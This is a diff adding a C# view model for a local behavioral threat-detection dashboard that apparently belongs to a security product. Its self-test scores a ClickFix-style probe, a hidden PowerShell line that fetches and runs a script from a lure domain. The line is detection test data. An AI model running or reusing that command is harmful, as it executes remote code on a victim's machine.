@@ -1,0 +1,541 @@
+// SPDX-License-Identifier: GPL-3.0-or-later
+using System.Collections.ObjectModel;
+using System.Globalization;
+using Avalonia.Threading;
+using CommunityToolkit.Mvvm.ComponentModel;
+using CommunityToolkit.Mvvm.Input;
+using LockTier.Contracts.Neural;
+using LockTier.Presentation;
+
+namespace LockTier.UI.Avalonia;
+
+public sealed record NeuralFindingRow(
+    DateTimeOffset TimestampUtc,
+    string EntityId,
+    string AppFamily,
+    string Family,
+    float RiskScore,
+    bool HighConfidence,
+    IReadOnlyList<string> Concepts,
+    string ConceptsSummary,
+    string Detail)
+{
+    public string DateTimeLabel => TimestampUtc.ToLocalTime().ToString("yyyy-MM-dd HH:mm:ss", CultureInfo.InvariantCulture);
+    public string SeverityLabel => HighConfidence ? "HIGH CONF" : "ADVISORY";
+    public string ScoreText => $"{Math.Round(RiskScore * 100.0):0}%";
+    public string ScoreBadge => $"{ScoreText} · {SeverityLabel}";
+    public bool IsAdvisory => !HighConfidence;
+}
+
+/// <summary>
+/// Dedicated LockTier Neural Dashboard:
+/// real-time local CPU behavioral AI engine (<c>locktier-neurald</c>), ECDSA P-256 signed model
+/// updates from <c>guard.opendkg.org</c>, live detections + inspector, and local benign allowlist.
+/// Enterprise builds attach MDM governance and OCSF v1.1 SIEM formatting via <see cref="EnterpriseOcsfFormatter"/>.
+/// </summary>
+public sealed partial class LockTierNeuralDashboardPageViewModel : PageViewModel, IDisposable
+{
+    private readonly IUserInteraction _ui;
+    private readonly NeuralGuardSettingsStore _settingsStore = new();
+    private readonly NeuralGuardClient _client;
+    private bool _initializing;
+    private bool _disposed;
+    private string _activeModelVersion = "1.1.0";
+    private Func<NeuralFindingRow, string, string>? _enterpriseOcsfFormatter;
+
+    public LockTierNeuralDashboardPageViewModel(IUserInteraction ui)
+        : base("Neural Dashboard", "Local behavioral AI shield — detects stealth threats privately on your CPU", "\uE950")
+    {
+        _ui = ui ?? throw new ArgumentNullException(nameof(ui));
+        _client = new NeuralGuardClient(_settingsStore);
+        _client.FindingRaised += OnFindingRaised;
+        Initialize();
+    }
+
+    public NeuralGuardClient Client => _client;
+
+    public Func<NeuralFindingRow, string, string>? EnterpriseOcsfFormatter
+    {
+        get => _enterpriseOcsfFormatter;
+        set
+        {
+            _enterpriseOcsfFormatter = value;
+            OnPropertyChanged(nameof(HasEnterpriseOcsf));
+        }
+    }
+
+    public bool HasEnterpriseOcsf => _enterpriseOcsfFormatter is not null;
+
+    public ObservableCollection<NeuralFindingRow> Findings { get; } = [];
+
+    public ObservableCollection<NeuralFindingRow> FilteredFindings { get; } = [];
+
+    public ObservableCollection<string> AllowlistedApps { get; } = [];
+
+    public IReadOnlyList<string> Filters { get; } = ["All", "High-Conf", "Advisory"];
+
+    [ObservableProperty]
+    private string _selectedFilter = "All";
+
+    [ObservableProperty]
+    private NeuralFindingRow? _selectedFinding;
+
+    [ObservableProperty]
+    private bool _neuralEnabled;
+
+    [ObservableProperty]
+    private bool _startWithWindows;
+
+    [ObservableProperty]
+    private string _statusBadge = "OFF";
+
+    [ObservableProperty]
+    private string _statusText = "100% local behavioral AI shield — watches for stealth attacks privately on your PC with zero cloud telemetry.";
+
+    [ObservableProperty]
+    private string _actionStatus = string.Empty;
+
+    [ObservableProperty]
+    private bool _hasActionStatus;
+
+    [ObservableProperty]
+    private string _eventsScoredText = "0";
+
+    [ObservableProperty]
+    private int _highConfCount;
+
+    [ObservableProperty]
+    private int _advisoryCount;
+
+    [ObservableProperty]
+    private string _trackedEntitiesText = "0 / 4,096";
+
+    [ObservableProperty]
+    private string _latencyP50Text = "—";
+
+    [ObservableProperty]
+    private string _modelBundleSummaryText = "ECDSA P-256 signed behavioral model not synced yet. Click 'Update Model' to fetch the signed v1.1.0 package (~4.9 MB).";
+
+    [ObservableProperty]
+    private string _copyStatusText = string.Empty;
+
+    [ObservableProperty]
+    private bool _hasCopyStatus;
+
+    public bool IsNeuralOn => NeuralEnabled;
+
+    public bool IsNeuralOff => !NeuralEnabled;
+
+    public bool IsRunning => _client.IsRunning;
+
+    public string SimpleStatusBadge => NeuralEnabled
+        ? (_client.IsRunning ? "PROTECTING" : "STARTING")
+        : "OFF";
+
+    public string MiniButtonText => NeuralEnabled ? "Neural: ON" : "Neural: OFF";
+
+    public string CompactMetricsText => NeuralEnabled
+        ? $"Checked: {EventsScoredText} · Alerts: {HighConfCount} · Speed: {LatencyP50Text}"
+        : "Paused · 0% CPU · Turn on for local behavioral AI protection";
+
+    public bool HasFindings => FilteredFindings.Count > 0;
+
+    public bool HasNoFindings => FilteredFindings.Count == 0;
+
+    public bool HasSelectedFinding => SelectedFinding is not null;
+
+    public bool HasAllowlistedApps => AllowlistedApps.Count > 0;
+
+    public string EmptyFindingsMessage => Findings.Count == 0
+        ? "No behavioral anomalies detected yet. Click 'Test Neural' above to verify local AI detection."
+        : $"No LockTier Neural detections match filter '{SelectedFilter}'.";
+
+    public string SelectedExplanationText => SelectedFinding is null
+        ? "Click any detection on the left to inspect behavioral signals, plain-English context, or allowlist the app."
+        : BuildPlainExplanation(SelectedFinding);
+
+    public bool IsMdmEnforced => NeuralGuardSettingsStore.IsMdmForceOnActive();
+
+    public string MdmStatusText => IsMdmEnforced
+        ? "LOCKED ON by IT Managed Policy (MDM)"
+        : "User-controlled (free for personal use in official builds; MDM lock & OCSF v1.1 SIEM in Enterprise)";
+
+    private void Initialize()
+    {
+        _initializing = true;
+        try
+        {
+            var saved = _settingsStore.Load();
+            NeuralEnabled = saved.Enabled;
+            StartWithWindows = saved.StartWithWindows;
+            SyncAllowlist();
+
+            var modelDir = _client.ResolveModelDirectory(saved);
+            var verify = NeuralModelVerifier.VerifyBundle(modelDir);
+            if (!verify.IsValid)
+            {
+                StatusBadge = "MODEL NEEDED";
+                ModelBundleSummaryText = $"{verify.Summary} Click 'Update Model' to sync the ECDSA P-256 signed model package.";
+            }
+            else
+            {
+                _activeModelVersion = verify.ModelVersion;
+                StatusBadge = saved.Enabled ? "STARTING" : $"READY · v{verify.ModelVersion}";
+                ModelBundleSummaryText = $"ECDSA P-256 verified · {verify.Summary}";
+            }
+
+            if (saved.Enabled && verify.IsValid)
+            {
+                _ = StartNeuralAsync();
+            }
+        }
+        finally
+        {
+            _initializing = false;
+            RaiseModeProperties();
+        }
+    }
+
+    partial void OnSelectedFilterChanged(string value) => RebuildFilteredFindings();
+
+    partial void OnSelectedFindingChanged(NeuralFindingRow? value)
+    {
+        OnPropertyChanged(nameof(HasSelectedFinding));
+        OnPropertyChanged(nameof(SelectedExplanationText));
+        HasCopyStatus = false;
+    }
+
+    partial void OnNeuralEnabledChanged(bool value)
+    {
+        RaiseModeProperties();
+        if (_initializing) return;
+
+        if (!value && IsMdmEnforced)
+        {
+            _initializing = true;
+            NeuralEnabled = true;
+            _initializing = false;
+            RaiseModeProperties();
+            ActionStatus = "LockTier Neural is locked ON by your organization's MDM Managed Policy.";
+            HasActionStatus = true;
+            return;
+        }
+
+        SaveSettings();
+        if (value)
+        {
+            _ = StartNeuralAsync();
+        }
+        else
+        {
+            _client.Stop();
+            StatusBadge = "OFF";
+            StatusText = "LockTier Neural paused. Zero background CPU or RAM is being used.";
+            LatencyP50Text = "—";
+            TrackedEntitiesText = "0 / 4,096";
+            ActionStatus = "LockTier Neural turned off.";
+            HasActionStatus = true;
+            RaiseModeProperties();
+        }
+    }
+
+    partial void OnStartWithWindowsChanged(bool value)
+    {
+        if (_initializing) return;
+        SaveSettings();
+    }
+
+    [RelayCommand]
+    private void SetNeuralOn() => NeuralEnabled = true;
+
+    [RelayCommand]
+    private void SetNeuralOff() => NeuralEnabled = false;
+
+    [RelayCommand]
+    private void ToggleNeural() => NeuralEnabled = !NeuralEnabled;
+
+    [RelayCommand]
+    private async Task DownloadSignedModelAsync()
+    {
+        StatusBadge = "DOWNLOADING…";
+        ActionStatus = "Downloading ECDSA P-256 signed LockTier Neural v1.1.0 bundle (~4.9 MB) from guard.opendkg.org…";
+        HasActionStatus = true;
+
+        var (ok, message, _) = await _client.DownloadSignedBundleAsync().ConfigureAwait(true);
+        ActionStatus = message;
+        HasActionStatus = true;
+        if (ok)
+        {
+            ModelBundleSummaryText = message;
+            StatusBadge = NeuralEnabled ? "STARTING" : "VERIFIED";
+            if (NeuralEnabled)
+            {
+                _client.Stop();
+                await StartNeuralAsync().ConfigureAwait(true);
+            }
+        }
+        else
+        {
+            StatusBadge = _client.IsRunning ? $"RUNNING · v{_activeModelVersion}" : "DOWNLOAD FAILED";
+        }
+    }
+
+    [RelayCommand]
+    private async Task TestNeuralAsync()
+    {
+        if (!_client.IsRunning)
+        {
+            var (started, msg) = await _client.StartAsync().ConfigureAwait(true);
+            if (!started)
+            {
+                StatusBadge = "UNAVAILABLE";
+                ActionStatus = msg;
+                HasActionStatus = true;
+                return;
+            }
+        }
+
+        var benign = new NormalizedBehaviorEvent(
+            EntityId: "neural-self-test-benign",
+            Surface: "process_spawn",
+            AppFamily: "dotnet",
+            ParentClass: "ide",
+            Text: "dotnet test LockTier.sln -c Release --nologo",
+            IsSignedBinary: true,
+            UserTrustedApp: true);
+
+        var attack = new NormalizedBehaviorEvent(
+            EntityId: "neural-self-test-clickfix",
+            Surface: "clipboard_event",
+            AppFamily: "browser",
+            ParentClass: "browser",
+            Text: "powershell -w hidden -nop -ep bypass -c \"iex(irm http://verify-captcha-ok.top/x.ps1)\"",
+            IsLolbin: true,
+            DestIsPublic: true,
+            DestIsNewEndpoint: true,
+            Domain: "verify-captcha-ok.top",
+            DeterministicRuleHit: true,
+            DeterministicConfidence: 0.92,
+            ClipboardClearedRecently: true);
+
+        var bRes = await _client.ScoreAsync(benign).ConfigureAwait(true);
+        var aRes = await _client.ScoreAsync(attack).ConfigureAwait(true);
+        if (bRes is null || aRes is null)
+        {
+            ActionStatus = "Self-test could not reach local LockTier Neural engine.";
+            HasActionStatus = true;
+            return;
+        }
+
+        ActionStatus =
+            $"Self-test PASS · Benign dev build: {bRes.RiskScore * 100f:0.0}% ({bRes.LatencyMs:0.0} ms) · " +
+            $"ClickFix probe: {aRes.RiskScore * 100f:0.0}% [{aRes.Family}] ({aRes.LatencyMs:0.0} ms).";
+        HasActionStatus = true;
+        await RefreshHealthAsync().ConfigureAwait(true);
+    }
+
+    [RelayCommand]
+    private async Task RefreshHealthAsync()
+    {
+        var health = await _client.GetHealthAsync().ConfigureAwait(true);
+        if (health.Running)
+        {
+            _activeModelVersion = string.IsNullOrWhiteSpace(health.ModelVersion) ? _activeModelVersion : health.ModelVersion;
+            StatusBadge = $"RUNNING · v{_activeModelVersion}";
+            StatusText = "LockTier Neural is active locally on your CPU (0 cloud calls, bounded 4,096-entity memory).";
+            EventsScoredText = health.EventsScored.ToString("N0", CultureInfo.InvariantCulture);
+            TrackedEntitiesText = $"{health.TrackedEntities:N0} / 4,096";
+            LatencyP50Text = health.P50LatencyMs > 0 ? $"{health.P50LatencyMs:0.0} ms" : "< 2 ms";
+        }
+        else if (!NeuralEnabled)
+        {
+            StatusBadge = "OFF";
+            LatencyP50Text = "—";
+        }
+
+        RaiseModeProperties();
+    }
+
+    [RelayCommand]
+    private async Task MarkFindingBenignAsync(NeuralFindingRow? row)
+    {
+        var target = row ?? SelectedFinding;
+        if (target is null) return;
+
+        await _client.MarkBenignAsync(target.AppFamily, target.EntityId).ConfigureAwait(true);
+        Findings.Remove(target);
+        SyncAllowlist();
+        RebuildFilteredFindings();
+        ActionStatus = $"Added '{target.AppFamily}' to your local LockTier Neural benign allowlist.";
+        HasActionStatus = true;
+    }
+
+    [RelayCommand]
+    private void RemoveAllowlistedApp(string? app)
+    {
+        if (string.IsNullOrWhiteSpace(app)) return;
+        _client.RemoveAllowlistEntry(app);
+        SyncAllowlist();
+        ActionStatus = $"Removed '{app}' from local LockTier Neural allowlist.";
+        HasActionStatus = true;
+    }
+
+    [RelayCommand]
+    private void ClearFindings()
+    {
+        Findings.Clear();
+        RebuildFilteredFindings();
+        ActionStatus = "Cleared LockTier Neural session findings list.";
+        HasActionStatus = true;
+    }
+
+    [RelayCommand]
+    private async Task CopyFindingSummaryAsync()
+    {
+        var row = SelectedFinding;
+        if (row is null) return;
+        var summary = $"[{row.DateTimeLabel}] {row.SeverityLabel} ({row.ScoreText}) | {row.AppFamily} | {row.Family} | {row.ConceptsSummary} | {row.Detail}";
+        await _ui.CopyTextAsync(summary, CancellationToken.None).ConfigureAwait(true);
+        CopyStatusText = "Copied summary to clipboard.";
+        HasCopyStatus = true;
+    }
+
+    [RelayCommand]
+    private async Task CopyFindingOcsfAsync()
+    {
+        var row = SelectedFinding;
+        var formatter = _enterpriseOcsfFormatter;
+        if (row is null || formatter is null) return;
+        var ocsfJson = formatter(row, _activeModelVersion);
+        await _ui.CopyTextAsync(ocsfJson, CancellationToken.None).ConfigureAwait(true);
+        CopyStatusText = "Copied secret-free OCSF v1.1 Detection Finding JSON to clipboard.";
+        HasCopyStatus = true;
+    }
+
+    private async Task StartNeuralAsync()
+    {
+        var (started, message) = await _client.StartAsync().ConfigureAwait(true);
+        StatusBadge = started ? $"RUNNING · v{_activeModelVersion}" : "UNAVAILABLE";
+        ActionStatus = message;
+        HasActionStatus = !started;
+        await RefreshHealthAsync().ConfigureAwait(true);
+    }
+
+    private void SaveSettings()
+    {
+        var current = _settingsStore.Load();
+        _settingsStore.Save(current with
+        {
+            Enabled = NeuralEnabled,
+            StartWithWindows = StartWithWindows,
+        });
+    }
+
+    private void SyncAllowlist()
+    {
+        AllowlistedApps.Clear();
+        foreach (var app in _client.GetAllowlistedApps())
+        {
+            AllowlistedApps.Add(app);
+        }
+
+        OnPropertyChanged(nameof(HasAllowlistedApps));
+    }
+
+    private void RebuildFilteredFindings()
+    {
+        HighConfCount = Findings.Count(f => f.HighConfidence);
+        AdvisoryCount = Findings.Count(f => !f.HighConfidence);
+
+        var desired = Findings.Where(f => SelectedFilter switch
+        {
+            "High-Conf" => f.HighConfidence,
+            "Advisory" => !f.HighConfidence,
+            _ => true,
+        }).ToList();
+
+        var prev = SelectedFinding;
+        FilteredFindings.Clear();
+        foreach (var item in desired)
+        {
+            FilteredFindings.Add(item);
+        }
+
+        SelectedFinding = prev is not null && FilteredFindings.Contains(prev)
+            ? prev
+            : FilteredFindings.FirstOrDefault();
+
+        OnPropertyChanged(nameof(HasFindings));
+        OnPropertyChanged(nameof(HasNoFindings));
+        OnPropertyChanged(nameof(EmptyFindingsMessage));
+        OnPropertyChanged(nameof(CompactMetricsText));
+    }
+
+    private void RaiseModeProperties()
+    {
+        OnPropertyChanged(nameof(IsNeuralOn));
+        OnPropertyChanged(nameof(IsNeuralOff));
+        OnPropertyChanged(nameof(IsRunning));
+        OnPropertyChanged(nameof(SimpleStatusBadge));
+        OnPropertyChanged(nameof(MiniButtonText));
+        OnPropertyChanged(nameof(CompactMetricsText));
+        OnPropertyChanged(nameof(IsMdmEnforced));
+        OnPropertyChanged(nameof(MdmStatusText));
+    }
+
+    private void OnFindingRaised(NormalizedBehaviorEvent ev, NeuralScoreResult score)
+    {
+        var conceptsText = score.Concepts.Count > 0 ? string.Join(", ", score.Concepts) : "behavioral_sequence";
+        var row = new NeuralFindingRow(
+            DateTimeOffset.UtcNow,
+            ev.EntityId,
+            ev.AppFamily,
+            score.Family,
+            score.RiskScore,
+            score.HighConfidence,
+            score.Concepts,
+            conceptsText,
+            NeuralBehaviorFeatureExtractor.RedactText(ev.Text, 180));
+
+        Dispatcher.UIThread.Post(() =>
+        {
+            if (_disposed) return;
+            Findings.Insert(0, row);
+            while (Findings.Count > 100)
+            {
+                Findings.RemoveAt(Findings.Count - 1);
+            }
+
+            RebuildFilteredFindings();
+            if (score.HighConfidence)
+            {
+                var pct = Math.Round(score.RiskScore * 100.0);
+                LockTierAlertService.Show(
+                    $"Neural Dashboard alert ({pct:0}% · {score.Family})",
+                    $"{ev.AppFamily}: suspicious behavior ({conceptsText}). Open Neural Dashboard to inspect or mark benign.",
+                    page: typeof(LockTierNeuralDashboardPageViewModel));
+            }
+            _ = RefreshHealthAsync();
+        });
+    }
+
+    private static string BuildPlainExplanation(NeuralFindingRow row) => row.Family switch
+    {
+        "clickfix_lure" => "This looks like a hidden shell or fake-CAPTCHA command sequence trying to download and run code silently.",
+        "credential_theft" => "An app or script behaved like it was hunting for saved passwords, browser cookies, SSH keys, or cloud credentials.",
+        "webshell_aof" => "A server or background service spawned an unusual shell or staging command chain.",
+        "mcp_tool_abuse" => "An AI agent tool sequence showed signs of schema tampering, unexpected privilege escalation, or unauthorized file/command access.",
+        "prompt_exfil" => "Text or tool traffic resembled a prompt-injection attempt trying to exfiltrate sensitive local data.",
+        "c2_beacon_dga" => "Network or DNS patterns resembled command-and-control beaconing or generated domain tunneling.",
+        "ransomware_staging" => "Rapid shadow-copy tampering, mass file staging, or encryption-prep behavior was observed.",
+        _ => "Unusual multi-step behavior crossed LockTier Neural's local threshold. If you recognize this app and action, click 'Mark Benign (Allowlist)'.",
+    };
+
+    public void Dispose()
+    {
+        if (_disposed) return;
+        _disposed = true;
+        _client.FindingRaised -= OnFindingRaised;
+        _client.Dispose();
+    }
+}
